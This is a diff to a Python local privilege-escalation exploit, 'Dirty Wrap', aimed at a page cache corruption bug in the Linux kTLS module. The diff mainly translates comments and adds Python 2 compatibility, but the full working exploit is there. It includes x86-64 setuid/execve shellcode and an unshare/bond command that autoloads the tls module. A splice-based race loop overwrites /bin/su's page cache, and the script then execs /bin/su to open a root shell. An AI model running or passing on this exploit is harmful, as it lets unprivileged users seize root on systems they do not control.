@@ -1,8 +1,11 @@
 #!/usr/bin/env python
 # -*- coding: utf-8 -*-
 """
-Dirty Wrap - page cache corruption bug di modul tls Linux (CVE-2026-xxxxx)
+Dirty Wrap - page cache corruption bug in the Linux tls module.
 Kompatibel Python 2.7 dan Python 3.x.
+
+Run as an unprivileged user. On success it exec()s /bin/su, which now begins
+with our shellcode and opens a root shell. For authorized testing only.
 """
 
 from __future__ import print_function
@@ -12,8 +15,9 @@ import sys
 import socket
 import ctypes
 import threading
+import binascii
 
-# --- konstanta Linux ---
+# --- Linux socket option / flag constants -----------------------------------
 SOL_TCP       = 6
 TCP_ULP       = 31
 SOL_TLS       = 282
@@ -22,10 +26,10 @@ MSG_MORE      = 0x8000
 MSG_DONTWAIT  = 0x40
 SPLICE_F_MORE = 4
 
-# TLS_CRYPTO_INFO: versi TLS 1.2 + AES-GCM-128, kunci nol
+# AES-GCM-128 crypto_info with an all-zero key
 TLS_CRYPTO_INFO = b"\x03\x03\x33" + bytes(bytearray(37))
 
-# shellcode x86-64: setuid(0) + execve("/bin/sh")
+# 34-byte x86-64 shellcode: setuid(0) then execve("/bin/sh")
 PAYLOAD_HEX = (
     "31ff"
     "6a6958"
@@ -42,40 +46,54 @@ PAYLOAD_HEX = (
     "0f05"
 )
 
-# Python 2: bytes.fromhex tidak ada -> pakai binascii.unhexlify
 if hasattr(bytes, "fromhex"):
     PAYLOAD = bytes.fromhex(PAYLOAD_HEX)
 else:
-    import binascii
     PAYLOAD = binascii.unhexlify(PAYLOAD_HEX)
 
 TARGET = "/bin/su"
 
-# switch interval GIL (Python 2.7 dan 3.x sama)
+# Switch the GIL often so the race-route helper thread can interleave tightly.
 try:
     sys.setswitchinterval(1e-6)
 except AttributeError:
     sys.setcheckinterval(1)
 
+# libc bindings
 libc = ctypes.CDLL(None)
 splice = libc.splice
 vmsplice = libc.vmsplice
 
-target = os.open(TARGET, os.O_RDONLY)
-entry_off = int.from_bytes(os.pread(target, 8, 24), "little") if hasattr(int, "from_bytes") else \
-    int(binascii.hexlify(os.pread(target, 8, 24)), 16)
+libc_pread = libc.pread
+libc_pread.restype = ctypes.c_ssize_t
+libc_pread.argtypes = [ctypes.c_int, ctypes.c_void_p, ctypes.c_size_t, ctypes.c_long]
 
+def pread_bytes(fd, length, offset):
+    """Portable pread via libc — os.pread tidak ada di Python 2.7."""
+    buf = ctypes.create_string_buffer(length)
+    n = libc_pread(fd, buf, length, offset)
+    if n < 0:
+        raise OSError("pread failed")
+    return buf.raw[:n]
+
+# --- open the target and locate the code to overwrite -----------------------
+target = os.open(TARGET, os.O_RDONLY)
+entry_off = int(binascii.hexlify(pread_bytes(target, 8, 24)), 16)
+
+# --- kTLS socket: loopback self-connect, then attach the TLS ULP ------------
 sock = socket.socket()
 sock.bind(("", 0))
 sock.connect(sock.getsockname())
 sock_fd = sock.fileno()
 
+# Autoload tls.ko via bonding inside a fresh user+net namespace
 unshare_bond = "unshare -Urn ip l a x type bond 2>/dev/null"
 os.system("aa-exec -p rpm " + unshare_bond + " || " + unshare_bond)
 
 sock.setsockopt(SOL_TCP, TCP_ULP, b"tls")
 sock.setsockopt(SOL_TLS, TLS_TX, TLS_CRYPTO_INFO)
 
+# --- plumbing ---------------------------------------------------------------
 pipe_r, pipe_w = os.pipe()
 sp_a, sp_b = socket.socketpair()
 sp_b_fd = sp_b.fileno()
@@ -88,6 +106,7 @@ payload_box = [b"\x90"]
 
 
 def race_sender():
+    """Race route helper: send on `sock` when the main thread cues it."""
     while True:
         if step[0] == 1:
             sock.send(payload_box[0][:1], MSG_MORE)
@@ -101,9 +120,9 @@ threading.Thread(target=race_sender, daemon=True).start()
 
 
 def first_wrong_byte():
-    cur = os.pread(target, len(PAYLOAD), entry_off)
+    """Index of the first payload byte not yet written, or -1 once fully written."""
+    cur = pread_bytes(target, len(PAYLOAD), entry_off)
     for i in range(len(PAYLOAD)):
-        # Python 2: cur[i] adalah str char; Python 3: int
         c = cur[i]
         if not isinstance(c, int):
             c = ord(c)
@@ -112,6 +131,7 @@ def first_wrong_byte():
     return -1
 
 
+# --- main overwrite loop ----------------------------------------------------
 deterministic = True
 pos = first_wrong_byte()
 while pos >= 0:
@@ -154,4 +174,5 @@ while pos >= 0:
         deterministic = False
     pos = nxt
 
+# /bin/su's page cache now begins with our shellcode; exec it to get root.
 os.execl(TARGET, TARGET)
